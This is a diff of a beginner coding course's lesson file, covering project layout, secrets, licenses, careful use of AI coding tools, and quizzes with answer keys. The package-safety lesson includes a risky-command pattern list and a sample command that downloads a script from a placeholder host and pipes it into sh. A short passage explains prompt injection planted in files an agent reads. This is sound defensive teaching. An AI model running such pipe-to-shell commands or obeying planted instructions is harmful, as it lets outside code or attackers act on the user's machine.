-   hook:{q:"Kofi accidentally commits a file containing a password and pushes it to a public repository. Ten minutes later he deletes the file and pushes again. Is the password safe now?", options:["Yes: the file is gone","Yes, as long as nobody downloaded the repository in those ten minutes","No: the password is still in the Git history, so he must change the password itself","No, but deleting the whole repository fixes it completely"], answer:2, reveal:"Deleting a file only adds a new commit; the old commit still contains the password, and anyone can look at the history. Automated tools scan public repositories for leaked keys, and copies of the repository may already exist elsewhere. The fix is to **change the secret**. This lesson shows how to keep secrets out of a project in the first place, along with the other files that make a project easy to use and safe to share."},
+   hook:{q:"Kofi accidentally commits a file containing a password and pushes it to a public repository. Soon after, he deletes the file and pushes again. Is the password safe now?", options:["Yes: the file is gone","Yes, as long as nobody downloaded the repository before he deleted the file","No: the password is still in the Git history, so he must change the password itself","No, but deleting the whole repository fixes it completely"], answer:2, reveal:"Deleting a file only adds a new commit; the old commit still contains the password, and anyone can look at the history. Automated tools scan public repositories for leaked keys, and copies of the repository may already exist elsewhere. The fix is to **change the secret**. This lesson shows how to keep secrets out of a project in the first place, along with the other files that make a project easy to use and safe to share."},
    goals:[
      "Lay out a small project so that others can find their way around it",
      "Write a README that a stranger can follow",
@@ -824,12 +824,12 @@ ICA.addUnit({
    ],
    learn:[
     {h:"A place for everything", body:[
-      {lead:"A tidy project lets someone else, or you in a year, open the folder and understand it in a minute."},
+      {lead:"A tidy project lets someone else, or you in a year, open the folder and understand it quickly."},
       "Your turn 2 and parts of the Apply task **need a computer** with Git (Unit 7).",
       "A few files appear in thousands of projects, so people know where to look. Here is a small Python project, a garden planner, laid out the simple way that works for a beginner: the program and its tests side by side in the top folder.",
       {fig:'<svg viewBox="0 0 340 352"><text x="10" y="18">garden-planner/</text><path class="d-ink" d="M18,26 L18,298" stroke-width="1.5"/><path class="d-ink" d="M18,42 L30,42 M18,70 L30,70 M18,98 L30,98 M18,126 L30,126 M18,154 L30,154 M18,182 L30,182 M18,210 L30,210 M18,246 L30,246 M18,282 L30,282" stroke-width="1.5"/><rect class="d-sage" x="34" y="30" width="138" height="24" rx="4" stroke-width="1.5"/><text x="42" y="47">README.md</text><text class="s" x="182" y="47">what it is, how to run it</text><rect class="d-sage" x="34" y="58" width="138" height="24" rx="4" stroke-width="1.5"/><text x="42" y="75">LICENSE</text><text class="s" x="182" y="75">what others may do</text><rect class="d-sage" x="34" y="86" width="138" height="24" rx="4" stroke-width="1.5"/><text x="42" y="103">requirements.txt</text><text class="s" x="182" y="103">packages it needs</text><rect class="d-sage" x="34" y="114" width="138" height="24" rx="4" stroke-width="1.5"/><text x="42" y="131">.gitignore</text><text class="s" x="182" y="131">what Git should skip</text><rect class="d-sage" x="34" y="142" width="138" height="24" rx="4" stroke-width="1.5"/><text x="42" y="159">planner.py</text><text class="s" x="182" y="159">the program</text><rect class="d-sage" x="34" y="170" width="138" height="24" rx="4" stroke-width="1.5"/><text x="42" y="187">test_planner.py</text><text class="s" x="182" y="187">its tests</text><rect class="d-sage" x="34" y="198" width="138" height="24" rx="4" stroke-width="1.5"/><text x="42" y="215">.env.example</text><text class="s" x="182" y="215">setting names, fake values</text><rect class="d-rose" x="34" y="234" width="138" height="24" rx="4" stroke-width="1.5" stroke-dasharray="5 4"/><text x="42" y="251">.venv/</text><text class="s" x="182" y="251">rebuilt from requirements</text><rect class="d-rose" x="34" y="270" width="138" height="24" rx="4" stroke-width="1.5" stroke-dasharray="5 4"/><text x="42" y="287">.env</text><text class="s" x="182" y="287">real secrets: never shared</text><rect class="d-sage" x="10" y="318" width="18" height="12" rx="2" stroke-width="1.5"/><text class="s" x="34" y="329">committed to Git</text><rect class="d-rose" x="160" y="318" width="18" height="12" rx="2" stroke-width="1.5" stroke-dasharray="4 3"/><text class="s" x="184" y="329">ignored: stays on</text><text class="s" x="184" y="344">your computer</text></svg>', alt:"A folder tree for a project called garden-planner. Committed to Git: README.md (what it is and how to run it), LICENSE (what others may do), requirements.txt (the packages it needs), .gitignore (what Git should skip), planner.py (the program), test_planner.py (its tests) and .env.example (setting names with fake values). Shown dashed and ignored by Git, staying on your computer: the .venv folder, which is rebuilt from requirements.txt, and the .env file holding real secrets, which is never shared.", cap:"A small layout. The dashed items exist on your computer but are listed in `.gitignore`, so they never reach the repository."},
       "Because `planner.py` and `test_planner.py` are in the same folder, the test file can say `from planner import …`, exactly as in Lesson 6. Bigger projects often move the code into a `src/` folder and the tests into `tests/`. That needs one more setup step, so keep them side by side for now.",
-      "Use lowercase names with hyphens or underscores and no spaces. They are easier to type in a terminal (Unit 6)."
+      "Give files and folders lowercase names, with hyphens or underscores and no spaces. Such names are easier to type in a terminal (Unit 6). For a Python file that another file imports, use underscores: `import` can’t read a name with a hyphen in it."
     ]},
     {h:"The README: the front door", body:[
       "A **[[readme|README]]** is the first file people read. Code-hosting sites such as GitHub show it on the project’s main page. It is usually written in **Markdown** (`README.md`): plain text where a line that starts with `#` becomes a heading and a line that starts with `-` becomes a list item. A good README answers, briefly:",
@@ -863,7 +863,7 @@ ICA.addUnit({
         "The program never prints the key itself, only its length."
       ]},
       {h:"Your turn 3"},
-      "Type `weather.py` on the scratch page and run it. The Lab has no `WEATHER_API_KEY`, so you should see `Set WEATHER_API_KEY first (see README).` That is the program working correctly: it noticed the missing setting and said so, without crashing.",
+      "Type `weather.py` on the Scratchpad and run it. The Lab has no `WEATHER_API_KEY`, so you should see `Set WEATHER_API_KEY first (see README).` That is the program working correctly: it noticed the missing setting and said so, without crashing.",
       "On a computer, save `weather.py` in your `bill-test` folder, set the variable for one terminal window, and run the program there: in PowerShell, `$env:WEATHER_API_KEY = \"test-123\"` then `py weather.py`; on macOS or Linux, `export WEATHER_API_KEY=\"test-123\"` then `python3 weather.py`. You should see `Key loaded: 8 characters`. The setting lasts until you close that window.",
       {h:"The .env file"},
       "Many projects keep settings in a file called **`.env`** instead, with lines like `WEATHER_API_KEY=…`, loaded by a small package such as python-dotenv. That is fine **as long as `.env` is in `.gitignore`**. Commit a `.env.example` with the names and fake values, so others know what to set.",
@@ -878,7 +878,7 @@ ICA.addUnit({
         ["CC0","You give up your rights as far as the law allows","None"]
       ]},
       "MIT is called a **[[permissive-license|permissive]]** license: it has few conditions. The GPL is **copyleft**: the freedom must be passed on. Creative Commons licenses such as CC BY suit writing and images; Creative Commons doesn’t recommend them for software, apart from CC0.",
-      "The website choosealicense.com compares licenses in plain words. Two cautions: only license code that is yours (code from other projects keeps **its** license), and this is a summary, not legal advice. Laws differ between countries, and schools and employers often own what you write for them.",
+      "The website choosealicense.com compares licenses in plain words. Two cautions: only license code that is yours (code from other projects keeps **its** license), and this is a summary, not legal advice. Laws differ between countries. Employers often own the code you write for your job, and some schools have their own rules.",
       {h:"Common misconceptions"},
       {list:[
         "**“Public on GitHub means anyone can use it.”** Without a license, others can look at it but have no clear right to reuse it.",
@@ -953,9 +953,9 @@ ICA.addUnit({
     {h:"Why they help, and why they are sometimes wrong", body:[
       "A language model produces text that is **likely** after what came before, based on patterns in what it learned from. Very common tasks, such as a loop over a list or explaining a `TypeError`, appeared many times in that text, so the answers are often good. The same thing explains why they can be fluent, confident and wrong:",
       {list:[
-        "**It usually doesn’t run the code before answering.** Code that looks right isn’t always right.",
+        "**It often answers without running the code.** Code that looks right isn’t always right. Some tools do run code, but they only try the cases they chose.",
         "**It can invent things**, such as a function or a package that doesn’t exist, because the name looks likely. This is called **[[hallucination]]**.",
-        "**Its knowledge stops at a date**, so it may use an older version of a tool than yours.",
+        "**What it learned stops at a date.** Unless the tool looks things up, it may use an older version of a tool than yours.",
         "**It only knows what you show it**: the conversation, plus any files the tool reads. It can’t see your data, your other files or what you meant unless you include them."
       ]},
       {table:[
@@ -982,7 +982,7 @@ ICA.addUnit({
       ]},
       {tip:"Before you paste anything into a prompt, remove secrets and other people’s personal data (Lesson 12). Use made-up sample data that has the same shape as the real thing."},
       {h:"Your turn 1"},
-      "The examples in a good prompt are also tests. Write them down **before** you have any code. On the scratch page, type:",
+      "The examples in a good prompt are also tests. Write them down **before** you have any code. On the Scratchpad, type:",
       {code:['assert clean_phone("07-12 34") == "071234"','assert clean_phone("0712") == "0712"','assert clean_phone("") == ""','print("All checks passed")'].join("\n"), lang:"py", label:"Type this", pylab:"pl-hello"},
       "Run it. The Lab stops with `NameError` on line 1: `name 'clean_phone' is not defined`. That is expected: the function doesn’t exist yet. Your tests are ready and waiting for it.",
       {h:"Your turn 2"},
@@ -1003,7 +1003,7 @@ ICA.addUnit({
         "**Explain it back.** If you can’t explain a line in your own words, you don’t understand it yet.",
         "**Retype, don’t paste**, while you are learning. Typing makes you read.",
         "**Rebuild from memory** the next day, without help.",
-        "**Leave editor suggestions off** while you practice the basics. Think Python’s author held back on them for beginners, because they can be overwhelming."
+        "**Leave editor suggestions off** while you practice the basics. Allen Downey, the author of *Think Python*, chose not to use them for beginners, because they can be overwhelming."
       ]},
       "Used this way, AI tools can be excellent tutors: patient, available at any hour, and happy to explain the same thing five ways.",
       {h:"Common misconceptions"},
@@ -1028,12 +1028,12 @@ ICA.addUnit({
       {t:"It only happens when the internet connection is slow", why:"Connection speed doesn’t change what the model generates."}
     ]},
     {id:"t2u10-l4-x3", after:2, type:"sort", q:"Sort these parts of Fatima’s prompt by the job they do.", buckets:["Context","Constraint","Example"], items:[
-      {t:"“I’m a beginner using Python 3.12 on Windows.”", b:0, why:"Background about her and her setup, so the answer fits."},
+      {t:"“I’m a beginner using Python 3.15 on Windows.”", b:0, why:"Background about her and her setup, so the answer fits."},
       {t:"“Use only the standard library.”", b:1, why:"A rule the answer must follow."},
       {t:"“For `\"  Ana  \"` it should return `\"Ana\"`.”", b:2, why:"An input and the expected output, which pins down exactly what she means."},
       {t:"“Here is the full error message: …”", b:0, why:"The exact error is the most useful context when debugging."},
       {t:"“Don’t rename any existing functions.”", b:1, why:"A limit on what the tool may change."},
-      {t:"“And for `\"\"` (empty) → `\"\"`.”", b:2, why:"Another input with its expected output, this time for an edge case."}
+      {t:"“And `\"\"` (an empty string) should return `\"\"`.”", b:2, why:"Another input with its expected output, this time for an edge case."}
     ]},
     {id:"t2u10-l4-x6", after:3, type:"mcq", q:"Dmitri is learning loops. He asks a chat assistant to write all of his practice exercises and pastes the answers in. They all run. What’s the most useful change he could make?", options:[
       {t:"Try each exercise first, then ask for hints", ok:true, why:"Right. Then ask for a hint or an explanation of what he got stuck on, and rewrite the solution himself. The goal of practice is the skill, not the output. Hints and explanations keep him doing the thinking."},
@@ -1043,7 +1043,7 @@ ICA.addUnit({
     ]}
    ],
    apply:{intro:"Practice asking well. Use an AI tool only if you are allowed to and want to, and paste no private data.", tasks:[
-     {t:"Tests first, then a function", how:["Choose a small function you need, or use `count_vowels` from Your turn 2.","In the scratch page, write at least three `assert` tests for it, including an edge case, and `print(\"All checks passed\")`. Run: you get a `NameError`, because the function doesn’t exist yet.","Write the function yourself first. Run your tests.","If you use an AI tool: send your prompt from Your turn 2 in a new chat, paste its function in place of yours, and run the same tests. Compare the two versions."], write:"Paste your prompt and your tests. Did your function pass? Did the AI one?"}
+     {t:"Tests first, then a function", how:["Choose a small function you need, or use `count_vowels` from Your turn 2.","In the Scratchpad, write at least three `assert` tests for it, including an edge case, and `print(\"All checks passed\")`. Run: you get a `NameError`, because the function doesn’t exist yet.","Write the function yourself first. Run your tests.","If you use an AI tool: send your prompt from Your turn 2 in a new chat, paste its function in place of yours, and run the same tests. Compare the two versions."], write:"Paste your prompt and your tests. Did your function pass? Did the AI one?"}
    ], proof:"A prompt with context, a rule, two examples and a request to explain, and at least three tests written before the function."},
    read:[
      {book:"missing", where:"“Agentic Coding” → How AI models and agents work; Use cases"},
@@ -1071,7 +1071,7 @@ ICA.addUnit({
       {code:['def average(scores):','    total = 0','    for s in scores:','        if s:','            total += s','    return total / len(scores)','','','print(average([8, None, 6]))','print(average([]))'].join("\n"), lang:"py", label:"An AI suggestion, unreviewed", pylab:"pl-hello"},
       "`total += s` is a short way to write `total = total + s`. `if s:` is True for any number except 0, and False for `None`.",
       {h:"Your turn 1"},
-      "Paste the suggestion into the scratch page (tap **Copy**) and run it. You should see:",
+      "Paste the suggestion into the Scratchpad (tap **Copy**) and run it. You should see:",
       {ex:"4.666666666666667\nZeroDivisionError · line 6", label:"What the Lab shows", mono:true},
       "Two problems. Mei wanted `average([8, None, 6])` to be 7: the average of the two real scores. And an empty list crashes. Now **read** the code slowly to find why:",
       {list:[
@@ -1111,7 +1111,7 @@ ICA.addUnit({
       {h:"Check the documentation"},
       "When suggested code uses a function you don’t know, look it up in the **official documentation** before you trust it: docs.python.org for Python, or the package’s own documentation site. You can also ask the tool “Which documentation page describes this?”, then open that page yourself. If the page doesn’t exist, or doesn’t say that, trust the documentation, not the chat.",
       {h:"Your turn 4"},
-      "An AI answer used `statistics.middle()` to find the middle value of a list. Type this on the scratch page and run it:",
+      "An AI answer used `statistics.middle()` to find the middle value of a list. Type this on the Scratchpad and run it:",
       {code:['import statistics','','print(statistics.middle([3, 1, 2]))'].join("\n"), lang:"py", label:"Type this", pylab:"pl-hello"},
       "The Lab stops with `AttributeError` on line 3, and Python says `module 'statistics' has no attribute 'middle'`. The function was invented. The real one, which you’d find in the `statistics` page at docs.python.org, is `median`. Change `middle` to `median` and run again: `2`."
     ]},
@@ -1178,7 +1178,7 @@ ICA.addUnit({
         "**Write it down** in `requirements.txt` with its version (Lesson 5), so everyone installs the same checked package."
       ]},
       {h:"Your turn 1"},
-      "In your phone’s browser, open **pypi.org/project/pytest/**. Find three things on the page: a link to the source code (look under **Project links** or **Project details**), the release history, and the date of the newest release. Then try **pypi.org/project/csv-tidy-pro-helper/**, a name made up for this lesson. If PyPI says the page isn’t found, the package doesn’t exist. If a page does appear for a name you thought was invented, that is the warning sign: don’t install it."
+      "In a web browser, open **pypi.org/project/pytest/**. Find three things on the page: a link to the source code (look under **Project links** or **Project details**), the release history, and the date of the newest release. Then try **pypi.org/project/csv-tidy-pro-helper/**, a name made up for this lesson. If PyPI says the page isn’t found, the package doesn’t exist. If a page does appear for a name you thought was invented, that is the warning sign: don’t install it."
     ]},
     {h:"Prompt injection", body:[
       "A coding agent reads lots of text: your files, READMEs, web pages, error messages. It can’t reliably tell **your** instructions apart from instructions hidden inside that text. **[[prompt-injection|Prompt injection]]** is an attack that uses this: someone plants instructions where the agent will read them.",
@@ -1202,7 +1202,7 @@ ICA.addUnit({
       ]},
       {key:"Approval prompts only protect you if you read them. Never switch them off on a computer that holds anything you care about. Fully automatic modes belong only in a separate, throw-away environment, such as a virtual machine."},
       {h:"Your turn 2"},
-      "Here is a small reminder list in code. It doesn’t make anything safe, but writing it is good practice with lists, loops and tests. Type it on the scratch page:",
+      "Here is a small reminder list in code. It doesn’t make anything safe, but writing it is good practice with lists, loops and tests. Type it on the Scratchpad:",
       {code:['RISKY = ["rm -rf", "sudo ", "| sh", "| bash", "--force"]','','','def needs_a_closer_look(command):','    for pattern in RISKY:','        if pattern in command:','            return True','    return False','','','print(needs_a_closer_look("python3 -m pytest"))','print(needs_a_closer_look("curl -s https://get.example.net/fix.sh | sh"))'].join("\n"), lang:"py", label:"Type this", pylab:"pl-hello"},
       "After `return True`, press [[kbd:Enter]] and tap **⌫** 8 times, so `return False` lines up with `for`. Run it: you should see `False`, then `True`. `pattern in command` is True when the pattern appears anywhere inside the command text (Unit 8).",
       {h:"Your turn 3"},
@@ -1213,7 +1213,7 @@ ICA.addUnit({
       {list:[
         "**“If pip can install it, it’s safe.”** PyPI and npm let anyone publish. A package existing isn’t the same as a package being trustworthy.",
         "**“The agent asks permission, so it’s safe.”** It asks; **you** decide. Read what you approve.",
-        "**“Prompt injection only happens on dodgy websites.”** It can hide in any text an agent reads, including a README or a code comment in a project you downloaded.",
+        "**“Prompt injection only happens on suspicious websites.”** It can hide in any text an agent reads, including a README or a code comment in a project you downloaded.",
         "**“A simple checker like `needs_a_closer_look` keeps me safe.”** It is a reminder for practice. Real safety comes from reading every command yourself."
       ]}
     ]}
@@ -1245,12 +1245,12 @@ ICA.addUnit({
       {t:"Approve what he understands, and review the diff", ok:true, why:"Right. Approve commands he understands, then read the full diff of the changed files and run the tests himself before committing. Approval prompts are only a safeguard if he reads them, and reviewing the diff is how he knows what changed."},
       {t:"Turn off all approval prompts so it can work faster", why:"With no prompts, mistakes (or instructions hidden in files) run unchecked. Fully automatic modes belong only in a separate, throw-away environment."},
       {t:"Approve everything; agents never run harmful commands", why:"Agents can and do propose wrong or risky commands. The prompt exists so a person can say no."},
-      {t:"Refuse every request, so nothing can go wrong", why:"Then the tool can’t help at all. The point is to approve thoughtfully, not never."}
+      {t:"Refuse every request, so nothing can go wrong", why:"Then the tool can’t help at all. The point is to approve with care, not to refuse everything."}
     ]}
    ],
    apply:{intro:"Make the safety checks a habit.", tasks:[
      {t:"Investigate two packages", how:["Pick a package that an AI assistant or a tutorial suggested to you, or use `requests`.","Open pypi.org/project/NAME. Note: does it link to a source repository and documentation? When was the first release? Does the name match the documentation exactly?","Look up a second, well-known package, such as `pytest`, and compare.","Do **not** install anything; just look."], write:"What did you find for each package? Would you install them?"},
-     {t:"Your own command checker", how:["In the scratch page, start from `needs_a_closer_look` and its tests.","Add one more pattern from this lesson’s table, such as `npm install`, and a test that proves it is caught.","Add a test for a harmless command that must **not** be caught, such as `git status`."], write:"Paste your list of patterns and your tests."}
+     {t:"Your own command checker", how:["In the Scratchpad, start from `needs_a_closer_look` and its tests.","Add one more pattern from this lesson’s table, such as `npm install`, and a test that proves it is caught.","Add a test for a harmless command that must **not** be caught, such as `git status`."], write:"Paste your list of patterns and your tests."}
    ], proof:"Notes on two packages you checked on PyPI, and a tested `needs_a_closer_look` function with at least six asserts."},
    read:[
      {book:"missing", where:"“Agentic Coding” → What to watch out for", note:"Its exercises include running an agent in a separate, isolated environment."}
@@ -1277,7 +1277,7 @@ ICA.addUnit({
       ]},
       "When you need help with code that handles personal data, use **made-up sample data** with the same shape: the same columns, the same kinds of values, the same awkward cases (such as a missing phone number). The tool can see the problem, and nobody’s data leaves your computer.",
       {h:"Your turn 1"},
-      "Kenji’s club script counts members with no phone number. To ask for help safely, he makes fake data with the same shape. Type it on the scratch page. After `missing = missing + 1`, press [[kbd:Enter]] and tap **⌫** 8 times before the `print` line.",
+      "Kenji’s club script counts members with no phone number. To ask for help safely, he makes fake data with the same shape. Type it on the Scratchpad. After `missing = missing + 1`, press [[kbd:Enter]] and tap **⌫** 8 times before the `print` line.",
       {code:['phones = ["000-0001", "", "000-0003"]','missing = 0','for p in phones:','    if p == "":','        missing = missing + 1','print(f"{missing} of {len(phones)} members have no phone number")'].join("\n"), lang:"py", label:"Type this", pylab:"pl-hello"},
       {ex:"1 of 3 members have no phone number", label:"Expected output", mono:true},
       "The fake list has the same shape as the real one: strings, and one empty string for a missing number. Add a fourth fake number and a second empty string, and run again: `2 of 5 members have no phone number`."
@@ -1301,7 +1301,7 @@ ICA.addUnit({
       ]},
       "There is also a cost you can’t see. AI tools run in data centers that use electricity. The International Energy Agency reported that data-center electricity use rose 17% in 2025, and expects it to double by 2030, with AI-focused data centers growing fastest. Use AI when it helps; don’t regenerate answers again and again for fun.",
       {h:"Your turn 3"},
-      "A test of what you have learned in this unit, with no AI and no looking back. On the scratch page, write `clean_name(raw)` from Lesson 2 from memory, with a one-line docstring, and four `assert` tests: a normal name, a name with spaces around it, a name in capitals, and an empty string. End with `print(\"All checks passed\")`, and run it. If a test fails, decide whether the code or the test is wrong, and fix that one."
+      "A test of what you have learned in this unit, with no AI and no looking back. On the Scratchpad, write `clean_name(raw)` from Lesson 2 from memory, with a one-line docstring, and four `assert` tests: a normal name, a name with spaces around it, a name in capitals, and an empty string. End with `print(\"All checks passed\")`, and run it. If a test fails, decide whether the code or the test is wrong, and fix that one."
     ]},
     {h:"Your checklist", body:[
       "Here is a personal checklist to keep next to your editor whenever you use an AI tool:",
@@ -1320,8 +1320,8 @@ ICA.addUnit({
     ]},
     {h:"Where to go next", body:[
       {h:"You’ve finished Making with Code"},
-      "Look at what you can do now. You can build web pages with HTML, CSS and JavaScript and publish them. You can work in a terminal, keep history with Git, and write Python that automates real tasks. You can find bugs calmly, test your code, and organize it so others can use it. And you can use AI tools as a careful partner, not a passenger.",
-      "**Keep practicing in the Python Lab.** Open **Labs → Python Lab** and look for challenges without a ✓. The **Algorithms** group practices the ideas of Unit 9, the **Files and small automations** group those of Unit 10, and **Fix it and test it** has debugging practice and the `assert` challenge from Lesson 4. The Web Lab’s challenges are there for HTML, CSS and JavaScript.",
+      "Look at what you can do now. You can build web pages with HTML, CSS and JavaScript and publish them. You can work in a terminal, keep history with Git, and write Python that automates real tasks. You can find bugs calmly, test your code, and organize it so others can use it. And you can use AI tools with care, checking everything they give you.",
+      "**Keep practicing in the Python Lab.** Open **Labs → Python Lab** and look for challenges without a ✓. The **Algorithms** group practices the ideas of Unit 9, the **Files and small automations** group practices those of Unit 10, and **Fix it and test it** has debugging practice and the `assert` challenge from Lesson 4. The Web Lab’s challenges are there for HTML, CSS and JavaScript.",
       "**Start the Data Literacy track.** It is the natural next step after this one: reading numbers and charts critically, tidy data and cleaning it, honest charts, statistics without fear, and then R and SQL, which you practice in the Data Lab. Your Python habits carry straight over: careful checking, tests on small known cases, and clear records.",
       "**Build something you need.** A tool for your club, a script that tidies your photos, a page for a cause you care about. Keep it in Git, with tests and a README.",
       {h:"Your turn 4"},
@@ -1329,7 +1329,7 @@ ICA.addUnit({
       {tip:"Thank you for working through Making with Code. Whatever you build next, start small, keep it in Git, and be kind to the person who reads it later. Often, that’s you."},
       {h:"Common misconceptions"},
       {list:[
-        "**“Only the provider sees my prompts, so secrets are fine.”** A secret shared anywhere outside its home should be treated as leaked.",
+        "**“Only the provider sees my prompts, so secrets are fine.”** A secret shared anywhere it doesn’t belong should be treated as leaked.",
         "**“Disclosing AI use makes my work look worse.”** Honest disclosure is expected in many places, and hiding it can turn an allowed tool into cheating.",
         "**“AI output has no copyright questions.”** The rules are still being decided and differ by country and by tool, and copied code can carry a license.",
         "**“Good programmers use AI for everything.”** Good programmers choose when it helps, check what it gives them, and keep doing the thinking."
@@ -1370,17 +1370,17 @@ ICA.addUnit({
   ],
   checkpoint:["t2u10-q02","t2u10-q05","t2u10-q08","t2u10-q11","t2u10-q14","t2u10-q19","t2u10-q22","t2u10-q26","t2u10-q29","t2u10-q33","t2u10-q36","t2u10-q39"],
   cpBank:[
-    {id:"t2u10-cp01", lesson:"t2u10-l1", level:1, q:"Which name best fits a `True`/`False` value that says whether a volunteer has signed the safety form?", options:[{t:"`safety_form_record`", why:"That sounds like the form itself, not a yes-or-no answer about it."}, {t:"`HasSignedForm`", why:"In Python, capitalized words with no underscores are kept for classes, a different kind of name. Variables use snake case."}, {t:"`has_signed_form`", ok:true, why:"Yes-or-no values read best as questions. PEP 8 writes variable names in lowercase with underscores."}, {t:"`bool1`", why:"Say what a name holds, not its type. `bool1` tells the reader nothing."}]},
+    {id:"t2u10-cp01", lesson:"t2u10-l1", level:1, q:"Which name best fits a `True` or `False` value that says whether a volunteer has signed the safety form?", options:[{t:"`safety_form_record`", why:"That sounds like the form itself, not a yes-or-no answer about it."}, {t:"`HasSignedForm`", why:"In Python, capitalized words with no underscores are kept for classes, a different kind of name. Variables use snake case."}, {t:"`has_signed_form`", ok:true, why:"Yes-or-no values read best as questions. PEP 8 writes variable names in lowercase with underscores."}, {t:"`bool1`", why:"Say what a name holds, not its type. `bool1` tells the reader nothing."}]},
     {id:"t2u10-cp02", lesson:"t2u10-l7", level:2, q:"A comment says `# members get 10% off`, but the line below it is `price = price * 0.85`. What does PEP 8’s advice suggest?", options:[{t:"Fix it: a wrong comment is worse than no comment", ok:true, why:"Readers can’t tell which one is right. Check what the rule should be, then make the code and the comment agree."}, {t:"Leave it, because comments don’t change how code runs", why:"True for the computer, but people trust comments. A wrong one misleads the next reader."}, {t:"Delete every comment in the file", why:"Comments that explain why are valuable. Only the misleading one needs fixing."}, {t:"Run a formatter, which updates comments to match the code", why:"Formatters change layout only. They never check what a comment says."}]},
     {id:"t2u10-cp03", lesson:"t2u10-l6", level:3, q:"Kemal wants to rename the variable `total` to `order_total` throughout a long script. Why is his editor’s **Rename symbol** command safer than find-and-replace?", options:[{t:"Find-and-replace can only change one line at a time", why:"It can change every line at once. That’s the danger: it also changes matches inside other names and strings."}, {t:"It won’t also change text such as `subtotal`", ok:true, why:"Rename symbol understands the code and changes each place the variable is used. Plain find-and-replace changes every match of those letters."}, {t:"Rename symbol writes new tests for the renamed variable", why:"It only renames. Running your checks afterwards is still up to you."}, {t:"Rename symbol commits the change to Git for him", why:"It doesn’t commit. Rename, run the checks, then commit yourself."}]},
-    {id:"t2u10-cp04", lesson:"t2u10-l2", level:2, q:"A user reports that `clean_name(\"o'brien\")` crashes. Following the lesson, what should Ines do first?", options:[{t:"Fix the code straight away and close the report", why:"Without a test she can’t be sure it’s fixed, and the bug could come back unnoticed."}, {t:"Wrap every call in `try`/`except` so nothing ever crashes", why:"Hiding the crash doesn’t fix the bug. A failing test pins it down first."}, {t:"Ask users not to type apostrophes in names", why:"Names with apostrophes are normal. The code should handle them, and a test should prove it does."}, {t:"Write a failing test for the bug, then fix the code", ok:true, why:"Fix the code until that test passes. This regression test proves the fix works and stops the same bug from coming back later."}]},
+    {id:"t2u10-cp04", lesson:"t2u10-l2", level:2, q:"A user reports that `format_name(\"o'brien\")` crashes. Following the lesson, what should Ines do first?", options:[{t:"Fix the code straight away and close the report", why:"Without a test she can’t be sure it’s fixed, and the bug could come back unnoticed."}, {t:"Wrap every call in `try`/`except` so nothing ever crashes", why:"Hiding the crash doesn’t fix the bug. A failing test pins it down first."}, {t:"Ask users not to type apostrophes in names", why:"Names with apostrophes are normal. The code should handle them, and a test should prove it does."}, {t:"Write a failing test for the bug, then fix the code", ok:true, why:"Fix the code until that test passes. This regression test proves the fix works and stops the same bug from coming back later."}]},
     {id:"t2u10-cp05", lesson:"t2u10-l2", level:3, q:"Fatima asks an AI assistant for pytest tests for her `split_bill` function. It gives six tests, each with an expected value. What should she do before trusting them?", options:[{t:"Nothing: if all six pass, the function is correct", why:"Passing only shows the code matches those values. If a value is wrong, the test confirms the bug instead of catching it."}, {t:"Delete any test that fails", why:"A failing test may be catching a real bug. Check its expected value first."}, {t:"Work out each expected value herself", ok:true, why:"Expected answers must come from the specification, not from the code or a tool. A wrong expected value would happily confirm a bug."}, {t:"Ask the assistant to run the tests for her", why:"Running them doesn’t check whether the expected values are right. That needs her own reasoning."}]},
     {id:"t2u10-cp06", lesson:"t2u10-l8", level:3, q:"Mo’s `discount()` passes `ruff check`, was formatted by Black, and a coverage tool says his tests run 100% of its lines. What does he still **not** know?", options:[{t:"Whether it’s right for inputs his tests don’t check", ok:true, why:"Linters catch slips, formatters fix layout, and coverage shows which lines ran. None of them proves the answers are right for every input."}, {t:"Nothing: together these tools prove that it’s correct", why:"Each tool catches different problems. Even 100% coverage says nothing about untested inputs or a misunderstood requirement."}, {t:"Whether its layout follows PEP 8", why:"That’s exactly what the formatter took care of."}, {t:"Whether every line runs during the tests", why:"That’s exactly what 100% coverage tells him."}]},
     {id:"t2u10-cp07", lesson:"t2u10-l10", level:1, q:"`api_key = os.environ.get(\"WEATHER_API_KEY\")`. What is `api_key` if that environment variable hasn’t been set?", options:[{t:"An empty string, `\"\"`", why:"It gives `None`, not an empty string, when the variable isn’t set."}, {t:"The text `WEATHER_API_KEY`", why:"That’s the variable’s name. `.get` returns its value, or `None` if there isn’t one."}, {t:"The script stops with a KeyError", why:"`.get` doesn’t raise a KeyError. It returns `None` instead."}, {t:"`None`", ok:true, why:"`os.environ.get` returns `None` for a variable that isn’t set, so the script can explain what’s missing."}]},
     {id:"t2u10-cp08", lesson:"t2u10-l3", level:2, q:"Yesterday Ana made a `.venv`, activated it and installed `requests`. Today, in a new terminal window, `python3 app.py` fails with `ModuleNotFoundError: No module named 'requests'`. What’s the likely fix?", options:[{t:"Delete `.venv` and install everything again", why:"The environment is fine; it just isn’t active in this window."}, {t:"Activate `.venv` again in this terminal", ok:true, why:"Activation lasts only for one terminal window. Without it, the computer’s main Python runs, and `requests` isn’t installed there."}, {t:"Commit `.venv` to Git so it’s always there", why:"`.venv` should never be committed. It only needs activating."}, {t:"Run `python3 -m venv .venv` again", why:"That creates the environment but doesn’t activate it, so `python3` still means the computer’s main Python. Activate the existing `.venv` instead."}]},
     {id:"t2u10-cp09", lesson:"t2u10-l4", level:1, q:"For which of these jobs is a chat-based AI assistant usually most reliable?", options:[{t:"Knowing exactly what you meant but didn’t say", why:"It only knows what’s in its context. Unstated wishes are one of its weak spots."}, {t:"Writing code for your company’s private library", why:"It has never seen private code unless you show it, so it may invent functions."}, {t:"Explaining what a common error message means", ok:true, why:"Common tasks, such as explaining a `TypeError`, appear often in its training data, so answers are usually good. Still check them."}, {t:"Guaranteeing that its own code is secure", why:"It may suggest unsafe patterns that still work. Security needs your own review."}]},
     {id:"t2u10-cp10", lesson:"t2u10-l11", level:2, q:"An AI tool writes a function that passes all of Kofi’s tests, but its variables are called `a`, `b2` and `tmp`. What should he do before keeping it?", options:[{t:"Rename them clearly, and check he can explain each line", ok:true, why:"He’s responsible for every line he keeps. Clear names help the next reader, and explaining the code is part of the review loop."}, {t:"Keep it as it is, because passing tests means the review is done", why:"Testing is one step. Reading and understanding come before keeping, and unclear names make later changes harder."}, {t:"Run a formatter, which will choose better names", why:"Formatters change layout only, never names."}, {t:"Add a comment on each line saying what it does", why:"Comments that repeat the code are noise. Better names let the code explain itself."}]},
